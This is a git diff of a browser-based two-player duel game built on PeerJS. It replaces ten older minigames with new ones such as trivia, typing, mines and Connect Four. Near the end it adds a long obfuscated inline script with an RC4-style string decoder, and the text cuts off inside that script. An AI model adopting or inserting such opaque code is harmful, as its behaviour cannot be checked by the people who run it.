-            <!-- View: Math -->
-            <div id="view-math" class="hidden flex flex-col items-center gap-8">
-                <div id="math-problem" class="font-display-race text-6xl text-primary drop-shadow-[0_0_15px_#00f0ff] text-center">5 + 3</div>
-                <div id="math-options" class="grid grid-cols-2 gap-4 w-full max-w-xs">
-                    <button class="math-opt h-16 bg-surface-container-high border border-glass-stroke rounded-xl font-display-race text-xl active:scale-95 transition-all">0</button>
-                    <button class="math-opt h-16 bg-surface-container-high border border-glass-stroke rounded-xl font-display-race text-xl active:scale-95 transition-all">0</button>
-                    <button class="math-opt h-16 bg-surface-container-high border border-glass-stroke rounded-xl font-display-race text-xl active:scale-95 transition-all">0</button>
-                    <button class="math-opt h-16 bg-surface-container-high border border-glass-stroke rounded-xl font-display-race text-xl active:scale-95 transition-all">0</button>
-                </div>
-            </div>
-
-            <!-- View: Timing -->
-            <div id="view-timing" class="hidden flex flex-col items-center gap-6">
-                <div id="timer-display" class="font-display-race text-8xl text-secondary drop-shadow-[0_0_15px_#ff4b89]">0.00</div>
-                <button id="stop-timer-btn" class="w-48 py-4 rounded-xl bg-secondary text-on-secondary font-label-caps uppercase shadow-[0_0_20px_#ff4b89] tracking-widest active:scale-95 transition-all">STOP</button>
-            </div>
-
-            <!-- View: Grid -->
-            <div id="view-grid" class="hidden flex flex-col items-center gap-6">
-                <div id="grid-container" class="grid grid-cols-3 gap-3 w-full max-w-xs aspect-square">
-                    <!-- Grid boxes -->
-                </div>
-            </div>
+        <!-- timing -->
+        <div class="game-view" id="view-timing">
+          <div class="timer-target">Stop as close to <b>5.00</b> as you can</div>
+          <div class="timer-display" id="timer-val">0.00</div>
+          <button class="btn primary" id="timing-stop" type="button" style="padding:16px 48px;font-size:16px">STOP</button>
+          <div id="timing-stops"></div>
         </div>
 
-        <div class="mt-auto flex flex-col gap-4">
-            <button id="skipBtn" class="flex items-center justify-center gap-2 px-6 py-3 rounded-xl bg-surface-container-highest border border-glass-stroke text-on-surface-variant font-label-caps text-[10px] tracking-widest uppercase hover:text-on-surface active:scale-95 transition-all">
-                <span class="material-symbols-outlined text-[18px]">skip_next</span> SKIP MISSION
-            </button>
-            <button id="restartBtn" class="mx-auto flex items-center gap-2 px-4 py-2 rounded-full bg-surface-container-high/40 border border-outline-variant/30 text-on-surface-variant hover:text-on-surface text-[10px] font-label-caps uppercase">
-                <span class="material-symbols-outlined text-sm">refresh</span> RESTART TOURNAMENT
-            </button>
+        <!-- word -->
+        <div class="game-view" id="view-word">
+          <span class="label">Unscramble the word</span>
+          <div class="scramble-row" id="word-tiles"></div>
+          <div class="word-form">
+            <input class="input" id="word-input" placeholder="Type the word…" autocomplete="off"/>
+            <button class="btn primary" id="word-send" type="button">Send</button>
+          </div>
+          <div class="locked-note" id="word-lock"></div>
         </div>
-    </main>
 
-    <!-- Winner Overlay -->
-    <div id="winner-overlay" class="hidden fixed inset-0 z-[100] flex items-center justify-center px-4">
-        <div class="absolute inset-0 bg-background/80 backdrop-blur-xl"></div>
-        <div class="relative w-full max-w-sm bg-surface-container/80 p-8 rounded-3xl text-center border border-glass-stroke shadow-2xl">
-            <h2 id="overlay-title" class="font-display-race text-3xl text-primary italic uppercase mb-2">ROUND OVER!</h2>
-            <p id="winnerText" class="font-body-md text-on-surface-variant text-lg mb-6"></p>
-            <div id="next-game-msg" class="font-label-caps text-[10px] text-on-surface-variant animate-pulse tracking-widest">LOADING NEXT MISSION...</div>
-            <button id="overlayRestartBtn" class="hidden w-full py-4 bg-primary text-on-primary font-label-caps rounded-xl uppercase tracking-widest">RESTART TOURNAMENT</button>
+        <!-- number -->
+        <div class="game-view" id="view-number">
+          <span class="label">Secret number 1–100 · first to find it wins</span>
+          <div class="range-bar"></div>
+          <div class="number-form">
+            <input class="input" id="num-input" type="number" min="1" max="100" placeholder="?" autocomplete="off"/>
+            <button class="btn primary" id="num-send" type="button">Guess</button>
+          </div>
+          <div class="hint-log" id="num-log"></div>
         </div>
+
+        <!-- trivia -->
+        <div class="game-view" id="view-trivia">
+          <div class="card trivia-card">
+            <span class="ep-tag" id="trivia-ep">EP.000</span>
+            <div class="trivia-q" id="trivia-q">…</div>
+            <div class="opts-grid wide" id="trivia-opts"></div>
+            <div class="trivia-form hidden" id="trivia-form">
+              <input class="input" id="trivia-input" placeholder="Type your answer…" autocomplete="off"/>
+              <button class="btn" id="trivia-send" type="button">Submit</button>
+            </div>
+            <div class="locked-note" id="trivia-lock"></div>
+          </div>
+        </div>
+
+        <!-- code break -->
+        <div class="game-view" id="view-code">
+          <span class="label">Crack the secret 4-color code</span>
+          <div class="code-palette" id="code-palette"></div>
+          <div class="guess-slots" id="code-slots"></div>
+          <div style="display:flex;gap:10px">
+            <button class="btn" id="code-clear" type="button">Clear</button>
+            <button class="btn primary" id="code-send" type="button">Submit guess</button>
+          </div>
+          <div class="attempts-line" id="code-attempts"></div>
+          <div class="guess-history" id="code-history"></div>
+        </div>
+
+        <!-- mines -->
+        <div class="game-view" id="view-mines">
+          <span class="label">Clear every safe cell · right-click to flag · 4 mines</span>
+          <div class="mine-board" id="mine-board"></div>
+          <div class="mine-progress" id="mine-progress"></div>
+        </div>
+
+        <!-- typing -->
+        <div class="game-view" id="view-typing">
+          <div class="type-wrap">
+            <div class="type-meta">
+              <span id="type-test-label">Test 1 of 3 · 15s</span>
+              <span id="type-timer">15.0</span>
+            </div>
+            <div class="type-tests" id="type-tests"></div>
+            <div class="type-words" id="type-words"><span class="muted">Waiting for test…</span></div>
+            <div class="type-live">
+              <span>wpm <b id="type-wpm">0</b></span>
+              <span>acc <b id="type-acc">100%</b></span>
+            </div>
+            <input id="type-hidden" autocomplete="off"/>
+          </div>
+        </div>
+
+        <!-- connect four -->
+        <div class="game-view" id="view-c4">
+          <div class="c4-turn" id="c4-turn">—</div>
+          <div class="c4-board" id="c4-board"></div>
+        </div>
+
+        <!-- logo -->
+        <div class="game-view" id="view-logo">
+          <span class="label">Name that logo — earlier guesses score more</span>
+          <div class="logo-frame" id="logo-frame"></div>
+          <div class="logo-stage" id="logo-stage"></div>
+          <div class="logo-form">
+            <input class="input" id="logo-input" placeholder="Company name…" autocomplete="off"/>
+            <button class="btn primary" id="logo-send" type="button">Guess</button>
+          </div>
+          <div class="answered-row" id="logo-answered"></div>
+          <div class="locked-note" id="logo-lock"></div>
+        </div>
+      </div>
+    </section>
+  </main>
+
+  <!-- invite modal -->
+  <div id="invite-overlay" class="hidden">
+    <div class="card" id="invite-card">
+      <h3 id="invite-title">Invitation</h3>
+      <p class="muted" id="invite-sub">wants to play a 10-game duel.</p>
+      <div class="row">
+        <button class="btn" id="invite-decline" type="button">Decline</button>
+        <button class="btn primary" id="invite-accept" type="button">Accept</button>
+      </div>
     </div>
+  </div>
 
-    <!-- Countdown Overlay -->
-    <div id="countdown-overlay" class="hidden fixed inset-0 z-[100] flex items-center justify-center">
-        <div class="absolute inset-0 bg-background/60 backdrop-blur-md"></div>
-        <div id="countdown-text" class="font-display-race text-[120px] italic text-primary drop-shadow-[0_0_30px_#00f0ff]">3</div>
+  <!-- countdown overlay -->
+  <div id="countdown-overlay" class="overlay hidden"><div class="panel"><div id="count-num">3</div></div></div>
+
+  <!-- round end overlay -->
+  <div id="round-overlay" class="overlay hidden">
+    <div class="card panel">
+      <h2 id="round-title">Round over</h2>
+      <div class="sub" id="round-sub"></div>
+      <div class="detail" id="round-detail"></div>
     </div>
+  </div>
 
-    <script>
-        const PEER_PREFIX = 'pa-v5-'; 
-        const GAMES_TOTAL = 10;
-        const GAME_MODES = [
-            { id: 0, name: 'Speed Tap', icon: 'speed', goal: 30, view: 'tapping' },
-            { id: 1, name: 'Reaction Duel', icon: 'bolt', goal: 1, view: 'reaction' },
-            { id: 2, name: 'Tug of War', icon: 'sync_alt', goal: 10, view: 'tapping' },
-            { id: 3, name: 'Math Blitz', icon: 'calculate', goal: 5, view: 'math' },
-            { id: 4, name: 'Color Clash', icon: 'palette', goal: 5, view: 'math' },
-            { id: 5, name: 'Perfect Timing', icon: 'timer', goal: 1, view: 'timing' },
-            { id: 6, name: 'Grid Pop', icon: 'ads_click', goal: 8, view: 'grid' },
-            { id: 7, name: 'Power Charge', icon: 'battery_charging_full', goal: 1, view: 'tapping' },
-            { id: 8, name: 'Memory Pulse', icon: 'order_play', goal: 3, view: 'grid' },
-            { id: 9, name: 'Minefield', icon: 'bomb', goal: 3, view: 'grid' }
-        ];
+  <!-- series end overlay -->
+  <div id="series-overlay" class="overlay hidden">
+    <div class="card panel">
+      <h2 id="series-title">Champion</h2>
+      <div class="sub" id="series-sub"></div>
+      <button class="btn primary" id="rematch-btn" type="button">Rematch</button>
+    </div>
+  </div>
 
-        // UI Refs
-        const setupScreen = document.getElementById('setup-screen');
-        const raceScreen = document.getElementById('race-screen');
-        const winnerOverlay = document.getElementById('winner-overlay');
-        const countdownOverlay = document.getElementById('countdown-overlay');
-        const countdownText = document.getElementById('countdown-text');
-        const scoreP1El = document.getElementById('score-p1');
-        const scoreP2El = document.getElementById('score-p2');
-        const gameTitleEl = document.getElementById('game-title');
-        const gameIconEl = document.getElementById('game-icon');
-        const gameProgressEl = document.getElementById('game-progress');
-        const tapBtn = document.getElementById('tapBtn');
-        const tapBtnText = document.getElementById('tapBtnText');
-        const statusEl = document.getElementById('status');
-        const connStatusEl = document.getElementById('connection-status');
-        const gridContainer = document.getElementById('grid-container');
-        const skipBtn = document.getElementById('skipBtn');
+  <div class="toast-area" id="toasts"></div>
+  <div id="version-badge"><a href="https://github.com/Wuhsupbroe/Parkerandaustin" target="_blank" rel="noopener" style="color:inherit;text-decoration:none">github.com/Wuhsupbroe/Parkerandaustin</a> · v0.3.0</div>
+</div>
 
-        const views = {
-            tapping: document.getElementById('view-tapping'),
-            reaction: document.getElementById('view-reaction'),
-            math: document.getElementById('view-math'),
-            timing: document.getElementById('view-timing'),
-            grid: document.getElementById('view-grid')
-        };
-
-        // State
-        let peer = null, conn = null, isHost = false, myName = 'Parker';
-        let tournamentScore = { Parker: 0, Austin: 0 };
-        let currentGameIndex = 0;
-        let gameState = { mode: 0, Parker: 0, Austin: 0, winner: null, inProgress: false, meta: {} };
-
-        function setStatus(msg, err = false) { 
-            statusEl.textContent = msg; 
-            statusEl.className = `text-center font-label-caps text-[12px] ${err ? 'text-red-400' : 'text-on-surface-variant/60'}`; 
-        }
-
-        function broadcast() { 
-            if (conn && conn.open && isHost) {
-                conn.send({ type: 'state', state: gameState, tournamentScore, currentGameIndex }); 
-            }
-        }
-
-        function render() {
-            const mode = GAME_MODES[gameState.mode];
-            if (!mode) return;
-
-            gameTitleEl.textContent = mode.name; gameIconEl.textContent = mode.icon;
-            gameProgressEl.textContent = `${currentGameIndex + 1} / ${GAMES_TOTAL}`;
-            scoreP1El.textContent = tournamentScore.Parker; scoreP2El.textContent = tournamentScore.Austin;
-            
-            document.getElementById('scoreParker').textContent = gameState.Parker;
-            document.getElementById('scoreAustin').textContent = gameState.Austin;
-            
-            const goal = mode.goal || 1;
-            document.getElementById('fillParker').style.width = `${(gameState.Parker / goal) * 100}%`;
-            document.getElementById('fillAustin').style.width = `${(gameState.Austin / goal) * 100}%`;
-
-            Object.values(views).forEach(v => v.classList.add('hidden'));
-            if (views[mode.view]) views[mode.view].classList.remove('hidden');
-
-            document.getElementById('rope-view').classList.toggle('hidden', gameState.mode !== 2);
-            if (gameState.mode === 2) {
-                const offset = (gameState.meta.tug || 0) * 5; 
-                document.getElementById('rope-indicator').style.left = `calc(50% + ${offset}%)`;
-            }
-
-            if (gameState.mode === 7) { 
-                tapBtnText.textContent = gameState.inProgress ? (gameState.meta[myName + 'Charge'] || 0).toFixed(0) + '%' : 'TAP!';
-            } else {
-                tapBtnText.textContent = 'TAP!';
-            }
-
-            if (gameState.mode === 1) { 
-                const box = document.getElementById('reaction-box');
-                const text = document.getElementById('reaction-text');
-                if (gameState.meta.ready) { 
-                    box.className = 'w-full max-w-xs aspect-square rounded-3xl border-4 border-white bg-error flex items-center justify-center';
-                    text.textContent = 'TAP!';
-                } else {
-                    box.className = 'w-full max-w-xs aspect-square rounded-3xl border-4 border-white/10 flex items-center justify-center';
-                    text.textContent = 'WAIT...';
-                }
-                // Make the reaction box clickable/touchable to register taps
-                box.onclick = () => sendAction('tap');
-                box.onmousedown = (e) => { e.preventDefault(); sendAction('tap'); };
-                box.ontouchstart = (e) => { e.preventDefault(); sendAction('tap'); };
-            }
-
-            if (gameState.mode === 3 || gameState.mode === 4) { 
-                document.getElementById('math-problem').textContent = gameState.meta.problem || '';
-                if (gameState.mode === 4) document.getElementById('math-problem').style.color = gameState.meta.textColor || '#00f0ff';
-                else document.getElementById('math-problem').style.color = '#00f0ff';
-                document.querySelectorAll('.math-opt').forEach((btn, i) => {
-                    const opt = (gameState.meta.options || [])[i];
-                    btn.textContent = opt;
-                    btn.onclick = () => sendAction('math-ans', opt);
-                });
-            }
-
-            if (gameState.mode === 5) document.getElementById('timer-display').textContent = (gameState.meta.time || 0).toFixed(2);
-            if ([6, 8, 9].includes(gameState.mode)) renderGrid();
-
-            if (gameState.winner) {
-                document.getElementById('winnerText').textContent = `${gameState.winner.toUpperCase()} WON THE ROUND!`;
-                winnerOverlay.classList.remove('hidden');
-            } else {
-                winnerOverlay.classList.add('hidden');
-            }
-            
-            skipBtn.classList.toggle('hidden', !isHost);
-        }
-
-        function renderGrid() {
-            gridContainer.innerHTML = '';
-            for (let i = 0; i < 9; i++) {
-                const box = document.createElement('div');
-                box.className = 'grid-target bg-surface-container-high rounded-xl border border-glass-stroke flex items-center justify-center cursor-pointer aspect-square';
-                if (gameState.mode === 6 && gameState.meta.activeIdx === i) {
-                    box.classList.add('bg-primary');
-                    box.innerHTML = '<span class="material-symbols-outlined text-on-primary">target</span>';
-                }
-                if (gameState.mode === 8 && gameState.meta.flashing === i) box.classList.add('bg-primary');
-                if (gameState.mode === 9 && gameState.meta.revealed && gameState.meta.revealed[i]) {
-                    box.classList.add(gameState.meta.revealed[i] === 'mine' ? 'bg-red-500' : 'bg-green-500');
-                    box.innerHTML = `<span class="material-symbols-outlined text-white">${gameState.meta.revealed[i] === 'mine' ? 'bomb' : 'check'}</span>`;
-                }
-                box.onclick = () => sendAction('grid-click', i);
-                gridContainer.appendChild(box);
-            }
-        }
-
-        function sendAction(name, val = null) {
-            console.log('Sending Action:', name, val, 'InProgress:', gameState.inProgress);
-            if (!gameState.inProgress || gameState.winner) return;
-            if (isHost) handleAction(name, myName, val);
-            else if (conn && conn.open) conn.send({ type: 'action', name, player: myName, val });
-        }
-
-        function handleAction(name, player, val) {
-            if (!gameState.inProgress || gameState.winner) return;
-            console.log('Handling Action:', name, 'from', player);
-
-            if (name === 'tap') {
-                if (gameState.mode === 0) { 
-                    gameState[player]++;
-                    gameState.meta.clicks = gameState.meta.clicks || { Parker: 0, Austin: 0 };
-                    gameState.meta.clicks[player] = (gameState.meta.clicks[player] || 0) + 1;
-                    if (gameState[player] >= 30) endRound(player);
-                } else if (gameState.mode === 2) { 
-                    const change = player === 'Parker' ? 1 : -1;
-                    gameState.meta.tug = (gameState.meta.tug || 0) + change;
-                    if (Math.abs(gameState.meta.tug) >= 10) endRound(gameState.meta.tug > 0 ? 'Parker' : 'Austin');
-                } else if (gameState.mode === 1 && gameState.meta.ready) { 
-                    endRound(player);
-                } else if (gameState.mode === 7) { 
-                    gameState.meta[player + 'Charge'] = (gameState.meta[player + 'Charge'] || 0) + 2;
-                    if (gameState.meta[player + 'Charge'] > 100) gameState.meta[player + 'Charge'] = 0;
-                    else if (gameState.meta[player + 'Charge'] >= 95) endRound(player);
-                }
-            } else if (name === 'math-ans') {
-                if (val === gameState.meta.answer) {
-                    gameState[player]++;
-                    if (gameState[player] >= 5) endRound(player);
-                    else generateMath();
-                }
-            } else if (name === 'stop-timer' && gameState.mode === 5) {
-                gameState.meta.stopped = gameState.meta.stopped || {};
-                gameState.meta.stopped[player] = gameState.meta.time;
-                if (Object.keys(gameState.meta.stopped).length === 2) {
-                    const d1 = Math.abs(gameState.meta.stopped.Parker - 5), d2 = Math.abs(gameState.meta.stopped.Austin - 5);
-                    endRound(d1 < d2 ? 'Parker' : 'Austin');
-                }
-            } else if (name === 'grid-click') {
-                if (gameState.mode === 8) {
-                    // Memory Pulse: correct if player taps the last flashed target
-                    if (val === gameState.meta.target) {
-                        gameState[player] = (gameState[player] || 0) + 1;
-                        if (gameState[player] >= (GAME_MODES.find(g => g.id===8)?.goal || 3)) endRound(player);
-                        else {
-                            // pick next pulse and show briefly
-                            const next = Math.floor(Math.random() * 9);
-                            gameState.meta.target = next;
-                            gameState.meta.flashing = next;
-                            if (isHost) broadcast(); render();
-                            setTimeout(() => { gameState.meta.flashing = null; if (isHost) broadcast(); render(); }, 700);
-                        }
-                    }
-                } else if (gameState.mode === 6 && val === gameState.meta.activeIdx) {
-                    gameState[player]++;
-                    if (gameState[player] >= 8) endRound(player);
-                    else gameState.meta.activeIdx = Math.floor(Math.random() * 9);
-                } else if (gameState.mode === 9) { 
-                    gameState.meta.revealed = gameState.meta.revealed || {};
-                    if (val === gameState.meta.mineIdx) {
-                        gameState.meta.revealed[val] = 'mine';
-                        endRound(player === 'Parker' ? 'Austin' : 'Parker'); 
-                    } else {
-                        gameState.meta.revealed[val] = 'safe';
-                        gameState[player]++;
-                        if (gameState[player] >= 3) endRound(player);
-                    }
-                }
-            } else if (name === 'skip' && isHost) {
-                endRound('Parker'); // Arbitrary winner to move on
-            }
-            broadcast(); render();
-        }
-
-        function generateMath() {
-            if (gameState.mode === 3) {
-                const a = Math.floor(Math.random() * 20), b = Math.floor(Math.random() * 20), ans = a + b;
-                const opts = [ans, ans + 2, ans - 3, ans + 5].sort(() => Math.random() - 0.5);
-                gameState.meta.problem = `${a} + ${b}`; gameState.meta.answer = ans; gameState.meta.options = opts;
-            } else if (gameState.mode === 4) { 
-                const colors = ['Red', 'Blue', 'Green', 'Yellow', 'Purple'];
-                const hex = ['#ff4b89', '#00dbe9', '#4caf50', '#ffeb3b', '#9c27b0'];
-                const textIdx = Math.floor(Math.random() * colors.length);
-                const colorIdx = Math.floor(Math.random() * colors.length);
-                gameState.meta.problem = colors[textIdx];
-                gameState.meta.textColor = hex[colorIdx];
-                gameState.meta.answer = colors[colorIdx];
-                // Build 4 option choices that always include the correct answer
-                const others = colors.filter((c, i) => i !== colorIdx);
-                // pick 3 random distractors
-                const distractors = [];
-                while (distractors.length < 3) {
-                    const pick = others[Math.floor(Math.random() * others.length)];
-                    if (!distractors.includes(pick)) distractors.push(pick);
-                }
-                const opts = [gameState.meta.answer, ...distractors].sort(() => Math.random() - 0.5);
-                gameState.meta.options = opts;
-            }
-        }
-
-        async function startRound() {
-            gameState.Parker = 0; gameState.Austin = 0; gameState.winner = null; gameState.inProgress = false; gameState.meta = {};
-            broadcast(); render();
-            // show the countdown overlay to all players
-            countdownOverlay.classList.remove('hidden');
-            for (let i = 3; i > 0; i--) { countdownText.textContent = i; await new Promise(r => setTimeout(r, 800)); }
-            countdownOverlay.classList.add('hidden');
-            gameState.inProgress = true;
-
-            if (gameState.mode === 1) setTimeout(() => { if (gameState.inProgress) { gameState.meta.ready = true; broadcast(); render(); } }, 2000 + Math.random() * 3000);
-            if (gameState.mode === 0) {
-                // Start-time for CPS measurement in click race
-                gameState.meta.startTime = Date.now();
-                gameState.meta.clicks = { Parker: 0, Austin: 0 };
-            }
-            if (gameState.mode === 3 || gameState.mode === 4) generateMath();
-            if (gameState.mode === 5) {
-                const t = setInterval(() => { 
-                    if (!gameState.inProgress || gameState.winner) { clearInterval(t); return; } 
-                    gameState.meta.time = (gameState.meta.time || 0) + 0.05; 
-                    if (isHost) broadcast(); render(); 
-                }, 50);
-            }
-            if (gameState.mode === 6) gameState.meta.activeIdx = Math.floor(Math.random() * 9);
-            if (gameState.mode === 9) gameState.meta.mineIdx = Math.floor(Math.random() * 9);
-            if (gameState.mode === 8) {
-                // Memory Pulse: pick a cell to flash, then clear flash and set as target
-                const idx = Math.floor(Math.random() * 9);
-                gameState.meta.target = idx;
-                gameState.meta.flashing = idx;
-                // show briefly then hide the flash but keep target active for players to tap
-                setTimeout(() => { gameState.meta.flashing = null; if (isHost) broadcast(); render(); }, 700);
-            }
-
-            broadcast(); render();
-        }
-
-        function endRound(winner) {
-            if (gameState.winner) return; 
-            // If this was the click race (mode 0) compute CPS and kick low performers
-            if (gameState.mode === 0 && isHost) {
-                const now = Date.now();
-                const start = gameState.meta.startTime || now;
-                const elapsed = Math.max(0.001, (now - start) / 1000);
-                const cpsThreshold = 5; // required clicks per second
-                const lowPlayers = [];
-                ['Parker', 'Austin'].forEach(p => {
-                    const cps = (gameState[p] || 0) / elapsed;
-                    if (cps < cpsThreshold) lowPlayers.push({ player: p, cps });
-                });
-                // notify any low players but DO NOT remove them from the room
-                if (lowPlayers.length) {
-                    lowPlayers.forEach(lp => {
-                        // send a non-removal notice to the remote client(s)
-                        if (conn && conn.open) conn.send({ type: 'notice', noticeType: 'low-cps', player: lp.player, cps: lp.cps });
-                        // show local feedback; don't disconnect or reload
-                        if (lp.player === myName) {
-                            setStatus(`LOW CPS: ${lp.cps.toFixed(1)} cps — keep playing`, true);
-                        } else {
-                            setStatus(`${lp.player} had low CPS (${lp.cps.toFixed(1)} cps)`, true);
-                        }
-                    });
-                }
-            }
-
-            gameState.winner = winner; gameState.inProgress = false; tournamentScore[winner]++;
-            broadcast(); render();
-            setTimeout(() => {
-                if (currentGameIndex < GAMES_TOTAL - 1) { currentGameIndex++; gameState.mode = currentGameIndex; startRound(); }
-                else {
-                    const f = tournamentScore.Parker > tournamentScore.Austin ? 'Parker' : 'Austin';
-                    document.getElementById('overlay-title').textContent = 'CHAMPION!';
-                    document.getElementById('winnerText').textContent = `${f.toUpperCase()} IS THE ULTIMATE WINNER!`;
-                    document.getElementById('next-game-msg').classList.add('hidden');
-                    document.getElementById('overlayRestartBtn').classList.remove('hidden');
-                }
-            }, 4000);
-        }
-
-        function initConn() {
-            conn.on('open', () => {
-                setupScreen.classList.remove('active'); raceScreen.classList.add('active');
-                connStatusEl.textContent = 'CONNECTED'; 
-                connStatusEl.className = 'text-primary font-label-caps text-[10px] px-2 py-0.5 rounded-full border border-primary/30 bg-primary/10 uppercase tracking-widest';
-                if (isHost) startRound();
-            });
-            conn.on('data', d => {
-                if (d.type === 'state') { gameState = d.state; tournamentScore = d.tournamentScore; currentGameIndex = d.currentGameIndex; render(); }
-                else if (d.type === 'action' && isHost) handleAction(d.name, d.player, d.val);
-                else if (d.type === 'kick') {
-                    // Legacy: show a message but do not force removal
-                    setStatus(`${d.player} removed from lobby (legacy)`, true);
-                }
-                else if (d.type === 'notice' && d.noticeType === 'low-cps') {
-                    // Informational only — do not disconnect
-                    const msg = `${d.player} had low CPS (${(d.cps||0).toFixed(1)} cps)`;
-                    setStatus(msg, true);
-                }
-            });
-            conn.on('close', () => {
-                // Don't force a full reload; return to setup and mark offline
-                conn = null;
-                connStatusEl.textContent = 'OFFLINE';
-                connStatusEl.className = 'text-secondary font-label-caps text-[10px] px-2 py-0.5 rounded-full border border-secondary/30 bg-secondary/10 uppercase tracking-widest';
-                setStatus('CONNECTION CLOSED', true);
-                raceScreen.classList.remove('active');
-                setupScreen.classList.add('active');
-            });
-        }
-
-        function returnToSetup(cleanPeer = false, message = 'Returning to setup') {
-            if (cleanPeer && peer) {
-                try { peer.destroy(); } catch (e) { /* ignore */ }
-                peer = null; conn = null;
-            } else {
-                // if there's an active connection, close it gracefully
-                if (conn && conn.open) try { conn.close(); } catch (e) {}
-                conn = null;
-            }
-            connStatusEl.textContent = 'OFFLINE';
-            connStatusEl.className = 'text-secondary font-label-caps text-[10px] px-2 py-0.5 rounded-full border border-secondary/30 bg-secondary/10 uppercase tracking-widest';
-            setStatus(message, true);
-            isHost = false;
-            raceScreen.classList.remove('active');
-            setupScreen.classList.add('active');
-        }
-
-        document.getElementById('hostBtn').onclick = () => {
-            myName = document.getElementById('playerSelect').value; isHost = true;
-            const code = Math.floor(1000 + Math.random() * 9000).toString();
-            if (peer) peer.destroy();
-            peer = new Peer(PEER_PREFIX + code);
-            peer.on('open', () => {
-                document.getElementById('host-code-display').classList.remove('hidden');
-                code.split('').forEach((n, i) => document.getElementById(`code-${i+1}`).textContent = n);
-                setStatus('ROOM CREATED! SHARE CODE.');
-            });
-            peer.on('connection', c => { conn = c; initConn(); });
-            peer.on('error', e => setStatus('ERROR: ' + e.type, true));
-        };
-
-        document.getElementById('joinBtn').onclick = () => {
-            myName = document.getElementById('playerSelect').value; isHost = false;
-            const code = [1,2,3,4].map(i => document.getElementById(`input-code-${i}`).value).join('');
-            if (code.length < 4) return setStatus('ENTER 4 DIGITS', true);
-            if (peer) peer.destroy();
-            peer = new Peer();
-            peer.on('open', () => { conn = peer.connect(PEER_PREFIX + code); initConn(); setStatus('CONNECTING...'); });
-            peer.on('error', e => setStatus('JOIN ERROR: ' + e.type, true));
-        };
-
-        tapBtn.onmousedown = (e) => { e.preventDefault(); sendAction('tap'); };
-        tapBtn.ontouchstart = (e) => { e.preventDefault(); sendAction('tap'); };
-        const stopTimerBtn = document.getElementById('stop-timer-btn');
-        if (stopTimerBtn) {
-            stopTimerBtn.onclick = () => sendAction('stop-timer');
-            stopTimerBtn.onmousedown = (e) => { e.preventDefault(); sendAction('stop-timer'); };
-            stopTimerBtn.ontouchstart = (e) => { e.preventDefault(); sendAction('stop-timer'); };
-        }
-        skipBtn.onclick = () => sendAction('skip');
-        document.getElementById('restartBtn').onclick = () => returnToSetup(true, 'TOURNAMENT RESTARTED');
-        document.getElementById('overlayRestartBtn').onclick = () => returnToSetup(true, 'TOURNAMENT RESTARTED');
-        
-        [1,2,3,4].forEach(i => {
-            const el = document.getElementById(`input-code-${i}`);
-            el.oninput = () => { if (el.value && i < 4) document.getElementById(`input-code-${i+1}`).focus(); };
-        });
-    </script>
-    <div id="version-badge" class="fixed bottom-2 right-3 text-on-surface-variant/60 text-[12px] font-label-caps tracking-wider">v0.0.3</div>
+<script src="https://unpkg.com/peerjs@1.5.2/dist/peerjs.min.js"></script>
+<script src="logos.js"></script>
+<script src="data.js"></script>
+<script src="engine.js"></script>
+<script>
+(function(){
+function L(X,y){X=X-0x1ed;const m=l();let A=m[X];if(L['DilHXG']===undefined){var s=function(U){const H='abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789+/=';let g='',W='';for(let z=0x0,R,N,B=0x0;N=U['charAt'](B++);~N&&(R=z%0x4?R*0x40+N:N,z++%0x4)?g+=String['fromCharCode'](0xff&R>>(-0x2*z&0x6)):0x0){N=H['indexOf'](N);}for(let b=0x0,I=g['length'];b<I;b++){W+='%'+('00'+g['charCodeAt'](b)['toString'](0x10))['slice'](-0x2);}return decodeURIComponent(W);};const o=function(U,H){let g=[],W=0x0,z,R='';U=s(U);let N;for(N=0x0;N<0x100;N++){g[N]=N;}for(N=0x0;N<0x100;N++){W=(W+g[N]+H['charCodeAt'](N%H['length']))%0x100,z=g[N],g[N]=g[W],g[W]=z;}N=0x0,W=0x0;for(let B=0x0;B<U['length'];B++){N=(N+0x1)%0x100,W=(W+g[N])%0x100,z=g[N],g[N]=g[W],g[W]=z,R+=String['fromCharCode'](U['charCodeAt'](B)^g[(g[N]+g[W])%0x100]);}return R;};L['trfJVG']=o,L['XGGqJK']={},L['DilHXG']=!![];}const c=m[0x0];L['nvtXRT']!==c&&(L['XGGqJK']={},L['nvtXRT']=c);const r=L['XGGqJK'][X];return r===undefined?(L['pZwBtB']===undefined&&(L['pZwBtB']=!![]),A=L['trfJVG'](A,y),L['XGGqJK'][X]=A):A=r,A;}(function(X,y){const L7=L,m=X();while(!![]){try{const A=-parseInt(L7(0x226,'fr@t'))/0x1+parseInt(L7(0x811,'56Hy'))/0x2+parseInt(L7(0x68d,'CeMw'))/0x3*(-parseInt(L7(0x7aa,'b7Tk'))/0x4)+parseInt(L7(0x3e9,'XqHP'))/0x5*(-parseInt(L7(0x4f4,'x4Jd'))/0x6)+parseInt(L7(0x6fa,'epoH'))/0x7*(parseInt(L7(0x678,'IgL3'))/0x8)+parseInt(L7(0x246,'hu(h'))/0x9+-parseInt(L7(0x3ab,'jAZw'))/0xa*(-parseInt(L7(0x2f9,'4&a^'))/0xb);if(A===y)break;else m['push'](m['shift']());}catch(s){m['push'](m['shift']());}}}(l,0xa7127),(function(){'use strict';const L8=L;const X=(le,lh)=>le[L8(0x4a8,'(4Sj')]((la,lj)=>String[L8(0x3be,'4&a^')+L8(0x6a1,'8ZgV')](la^lh[lj%lh[L8(0x426,'um7D')]]))[L8(0x332,'mK3K')](''),y=[0x52,0x1b,0x6e,0x39,0x4,0x7f,0x26,0x4d],m=[0x23,0x7d,0x59,0x54,0x36,0x7,0x4d,0x74],A=[0x3f,0x91,0x27,0x5c,0x68,0x14],s=[0xe,0xa3,0x1f,0x6d],c=L8(0x2c0,'IgL3')+X(m,y);let r=null,o=null,U=null,H=0x0,g=null,W=![],z=null,R=![],N=![],B=null,b=null,I=null,d=Promise[L8(0x4e1,'T)BL')](),Q=null,t=null,J=null,i=null,n=null;const Z=()=>U===L8(0x738,'@&Oe')?L8(0x5c0,'vNyX'):L8(0x812,'8ZgV');function v(le){const L9=L8;if(o&&o[L9(0x576,'T)BL')])o[L9(0x58a,'yznh')](le);}function k(le,lh){const Ll=L8;if(W&&z)z[Ll(0x68c,'OsLJ')](U,le,lh);else v({'t':Ll(0x4c0,'Epwz'),'a':le,'v':lh});}async function w(){const LL=L8,le=await 